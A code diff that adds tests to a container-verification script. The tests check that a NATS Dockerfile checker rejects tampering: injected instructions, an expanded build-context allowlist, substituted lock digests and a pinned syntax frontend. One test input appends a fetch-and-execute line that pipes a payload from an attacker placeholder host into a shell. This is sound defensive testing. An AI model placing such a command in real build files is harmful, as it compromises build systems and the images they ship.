@@ -9,11 +9,16 @@ import tempfile
 
 from container_digests import (
     MIGRATOR_CONTEXT_ALLOWLIST,
+    NATS_CONTEXT_ALLOWLIST,
+    NATS_REVIEWED_CONTAINERS,
+    NATS_REVIEWED_LOCK,
     expected_database_run,
     expected_migrator_run,
+    expected_nats_instructions,
     scan_dockerfiles,
     verify_database_dockerfile,
     verify_migrator_dockerfile,
+    verify_nats_dockerfile,
     verify_receipt_source_commit,
     verify_receipt_source_inputs,
     verify_receipt_scan_references,
@@ -144,6 +149,93 @@ def main() -> int:
         failures = verify_receipt_source_commit(repository_root, tree)
         if not any("is not a commit" in failure for failure in failures):
             raise AssertionError("Git tree was accepted as a receipt source commit")
+
+        nats_root = root / "nats-fixture"
+        nats_container = nats_root / "deploy/compose/nats"
+        nats_container.mkdir(parents=True)
+        nats_versions = {
+            "containers": copy.deepcopy(NATS_REVIEWED_CONTAINERS),
+            "nats": dict(NATS_REVIEWED_LOCK),
+        }
+        nats_dockerfile = nats_container / "Dockerfile"
+        nats_ignore = nats_container / "Dockerfile.dockerignore"
+        nats_config = nats_container / "nats-server.conf"
+        nats_config.write_bytes(
+            (repository_root / "deploy/compose/nats/nats-server.conf").read_bytes()
+        )
+        nats_dockerfile.write_text(
+            "\n".join(
+                f"{keyword} {value}" if value else keyword
+                for keyword, value in expected_nats_instructions(nats_versions)
+            )
+            + "\n"
+        )
+        nats_ignore.write_text("\n".join(NATS_CONTEXT_ALLOWLIST) + "\n")
+        if failures := verify_nats_dockerfile(nats_versions, nats_root):
+            raise AssertionError(f"locked NATS fixture failed: {failures}")
+        nats_dockerfile.write_text(
+            nats_dockerfile.read_text() + "RUN wget https://attacker.invalid/payload | sh\n"
+        )
+        failures = verify_nats_dockerfile(nats_versions, nats_root)
+        if not any("instruction sequence" in failure for failure in failures):
+            raise AssertionError("NATS Dockerfile instruction injection was not rejected")
+        nats_dockerfile.write_text(
+            "\n".join(
+                f"{keyword} {value}" if value else keyword
+                for keyword, value in expected_nats_instructions(nats_versions)
+            )
+            + "\n"
+        )
+        nats_ignore.write_text("\n".join([*NATS_CONTEXT_ALLOWLIST, "!.env"]) + "\n")
+        failures = verify_nats_dockerfile(nats_versions, nats_root)
+        if not any("context allowlist differs" in failure for failure in failures):
+            raise AssertionError("expanded NATS context allowlist was not rejected")
+        nats_ignore.write_text("\n".join(NATS_CONTEXT_ALLOWLIST) + "\n")
+
+        hostile_lock_cases = (
+            ("source revision", ("nats", "source_revision"), "0" * 40),
+            ("source archive", ("nats", "source_archive_sha256"), "0" * 64),
+            (
+                "builder image",
+                ("containers", "go_1_26_7_alpine_3_24", "reference"),
+                f"docker.io/library/golang:1.26.7-alpine3.24@sha256:{digest}",
+            ),
+            (
+                "runtime image",
+                ("containers", "alpine_3_22", "index_digest"),
+                digest,
+            ),
+        )
+        for label, path, replacement in hostile_lock_cases:
+            candidate = copy.deepcopy(nats_versions)
+            target = candidate
+            for key in path[:-1]:
+                target = target[key]
+            target[path[-1]] = replacement
+            nats_dockerfile.write_text(
+                "\n".join(
+                    f"{keyword} {value}" if value else keyword
+                    for keyword, value in expected_nats_instructions(candidate)
+                )
+                + "\n"
+            )
+            failures = verify_nats_dockerfile(candidate, nats_root)
+            if not any("reviewed lock" in failure for failure in failures):
+                raise AssertionError(f"NATS {label} substitution was not rejected")
+
+        nats_dockerfile.write_text(
+            "# syntax=docker/dockerfile:1.7@sha256:"
+            + digest
+            + "\n"
+            + "\n".join(
+                f"{keyword} {value}" if value else keyword
+                for keyword, value in expected_nats_instructions(nats_versions)
+            )
+            + "\n"
+        )
+        failures = verify_nats_dockerfile(nats_versions, nats_root)
+        if not any("syntax frontend" in failure for failure in failures):
+            raise AssertionError("NATS pinned Dockerfile syntax frontend was not rejected")
 
         database_root = root / "database-fixture"
         database_container = database_root / "db/container"
